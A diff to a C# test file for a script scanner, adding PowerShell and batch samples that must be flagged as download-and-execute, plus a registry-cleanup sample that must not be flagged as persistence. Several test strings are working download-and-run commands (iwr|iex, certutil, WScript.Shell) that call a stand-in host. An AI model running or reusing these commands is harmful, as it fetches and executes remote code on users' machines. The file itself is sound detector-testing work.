@@ -9,6 +9,8 @@ public class ScriptDetectionTests
     [Theory]
     [InlineData("update.ps1", "iwr http://203.0.113.7/p -UseBasicParsing | iex\r\n")]
     [InlineData("update.bat", "@echo off\r\ncertutil -urlcache -split -f http://203.0.113.7/a.exe %TEMP%\\a.exe\r\nstart \"\" %TEMP%\\a.exe\r\n")]
+    [InlineData("update2.ps1", "Invoke-WebRequest http://203.0.113.7/p/a.exe -OutFile $env:TEMP\\a.exe\r\n(New-Object -ComObject 'WScript.Shell').Run(\"$env:TEMP\\a.exe\")\r\n")]
+    [InlineData("update3.bat", "@echo off\r\ncertutil -urlcache -split -f http://203.0.113.7/a.exe delete.exe\r\nstart \"\" delete.exe\r\n")]
     [InlineData("update.vbs", "Set x = CreateObject(\"MSXML2.XMLHTTP\")\r\nx.Open \"GET\", \"http://203.0.113.7/a.exe\", False\r\nx.Send\r\nSet st = CreateObject(\"ADODB.Stream\")\r\nst.SaveToFile \"C:\\Users\\Public\\a.exe\", 2\r\nCreateObject(\"WScript.Shell\").Run \"C:\\Users\\Public\\a.exe\"\r\n")]
     public void Inspect_ScriptThatDownloadsAndRuns_IsNotAllowed(string name, string content)
     {
@@ -24,6 +26,14 @@ public class ScriptDetectionTests
         var analysis = InspectText("check-version.js", "var x = new ActiveXObject(\"MSXML2.XMLHTTP\");\r\nx.open(\"GET\", \"http://203.0.113.7/p/version.txt\", false);\r\nx.send();\r\nvar m = /version=(\\d+)/.exec(x.responseText);\r\nWScript.Echo(m ? m[1] : \"unknown\");\r\n");
 
         Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_RegistryFileRemovingAutorun_IsNotPersistence()
+    {
+        var analysis = InspectText("cleanup.reg", "Windows Registry Editor Version 5.00\r\n\r\n[-HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n");
+
+        Assert.DoesNotContain("Script.Persistence", analysis.Assessment!.Codes);
     }
 
     [Fact]
